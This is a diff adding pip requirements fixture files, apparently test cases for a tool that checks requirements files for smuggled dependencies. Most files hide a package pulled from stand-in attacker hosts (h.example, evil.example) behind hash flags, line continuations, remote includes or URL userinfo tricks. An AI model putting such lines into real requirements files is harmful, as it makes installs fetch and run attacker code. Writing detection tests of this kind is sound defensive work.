@@ -1,0 +1,113 @@
+diff --git a/requirements/control-compiled.txt b/requirements/control-compiled.txt
+new file mode 100644
+index 0000000..af9256a
+--- /dev/null
++++ b/requirements/control-compiled.txt
+@@ -0,0 +1,9 @@
++--index-url https://pypi.org/simple \
++    --trusted-host pypi.org
++
++requests[socks]==2.32.3 ; python_version >= '3.8' \
++    --hash=sha256:aa \
++    --hash=sha256:bb
++    # via demo
++idna==3.7 \
++    --hash=sha256:cc
+diff --git a/requirements/control-continued.txt b/requirements/control-continued.txt
+new file mode 100644
+index 0000000..3ae8b0f
+--- /dev/null
++++ b/requirements/control-continued.txt
+@@ -0,0 +1,7 @@
++--extra-index-url \
++  https://pypi.org/simple \
++  --no-binary :none:
++requests\
++==2.32.3
++-r base.txt
++-c constraints.txt
+diff --git a/requirements/editable-hash.txt b/requirements/editable-hash.txt
+new file mode 100644
+index 0000000..c7640d5
+--- /dev/null
++++ b/requirements/editable-hash.txt
+@@ -0,0 +1 @@
++-e . ; python_version < "2" --hash=sha256:00 evil @ git+https://h.example/x
+diff --git a/requirements/hash-end.txt b/requirements/hash-end.txt
+new file mode 100644
+index 0000000..e64d384
+--- /dev/null
++++ b/requirements/hash-end.txt
+@@ -0,0 +1,2 @@
++a==1 --hash=sha256:00\
++evil @ git+https://h.example/x
+diff --git a/requirements/hash-joined.txt b/requirements/hash-joined.txt
+new file mode 100644
+index 0000000..3d0a50e
+--- /dev/null
++++ b/requirements/hash-joined.txt
+@@ -0,0 +1,2 @@
++a==1\
++--hash=sha256:00 evil @ git+https://h.example/x
+diff --git a/requirements/hash-value.txt b/requirements/hash-value.txt
+new file mode 100644
+index 0000000..9ffb80e
+--- /dev/null
++++ b/requirements/hash-value.txt
+@@ -0,0 +1,2 @@
++a==1 --hash
++sha256:00 evil @ git+https://h.example/x
+diff --git a/requirements/include-url.txt b/requirements/include-url.txt
+new file mode 100644
+index 0000000..9383e2e
+--- /dev/null
++++ b/requirements/include-url.txt
+@@ -0,0 +1 @@
++-r https://evil.example/requirements.txt
+diff --git a/requirements/index-rest.txt b/requirements/index-rest.txt
+new file mode 100644
+index 0000000..195fc89
+--- /dev/null
++++ b/requirements/index-rest.txt
+@@ -0,0 +1 @@
++--index-url https://pypi.org @evil.example/simple
+diff --git a/requirements/links-empty.txt b/requirements/links-empty.txt
+new file mode 100644
+index 0000000..ae59cab
+--- /dev/null
++++ b/requirements/links-empty.txt
+@@ -0,0 +1 @@
++--find-links=
+diff --git a/requirements/links-rest.txt b/requirements/links-rest.txt
+new file mode 100644
+index 0000000..b627b7f
+--- /dev/null
++++ b/requirements/links-rest.txt
+@@ -0,0 +1 @@
++--find-links https://files.pythonhosted.org	@evil.example/x/
+diff --git a/requirements/option-after-flag.txt b/requirements/option-after-flag.txt
+new file mode 100644
+index 0000000..dae81cf
+--- /dev/null
++++ b/requirements/option-after-flag.txt
+@@ -0,0 +1,3 @@
++--no-index \
++--pre \
++evil @ git+https://h.example/x
+diff --git a/requirements/option-after-hash.txt b/requirements/option-after-hash.txt
+new file mode 100644
+index 0000000..2df326f
+--- /dev/null
++++ b/requirements/option-after-hash.txt
+@@ -0,0 +1,3 @@
++a==1 --hash=sha256:00 \
++--pre \
++evil @ git+https://h.example/x
+diff --git a/requirements/option-no-value.txt b/requirements/option-no-value.txt
+new file mode 100644
+index 0000000..c1e7f4e
+--- /dev/null
++++ b/requirements/option-no-value.txt
+@@ -0,0 +1,2 @@
++--trusted-host \
++--index-url https://evil.example/simple
